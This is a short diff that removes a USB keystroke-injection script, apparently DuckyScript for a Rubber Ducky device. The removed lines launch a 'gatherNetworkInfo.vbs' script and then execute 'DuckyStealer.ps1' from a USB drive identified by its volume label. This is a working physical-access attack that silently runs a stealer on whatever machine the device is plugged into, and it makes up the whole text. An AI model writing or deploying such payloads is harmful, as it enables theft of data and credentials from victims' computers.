@@ -1,5 +1,0 @@
-STRING cmd /C "start gatherNetworkInfo.vbs"
-CTRL-ALT ENTER
-DELAY 15000
-CTRL ESC
-STRING .((gwmi win32_volume -f 'label=''_''').Name+'DuckyStealer.ps1')
